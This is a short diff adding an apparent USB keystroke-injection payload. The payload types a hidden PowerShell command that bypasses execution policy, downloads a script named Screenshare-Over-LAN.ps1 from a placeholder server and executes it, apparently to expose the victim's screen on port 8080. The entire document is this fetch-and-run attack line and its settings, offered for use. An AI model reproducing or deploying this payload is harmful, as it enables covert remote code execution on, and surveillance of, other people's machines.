@@ -1,0 +1,3 @@
+DEFINE #SCRIPTURL https://yourserver.com/rawfile/Screenshare-Over-LAN.ps1
+DEFINE #PORT 8080
+STRING powershell -Ep Bypass -W H -C $port = #PORT;IRM #SCRIPTURL | iex
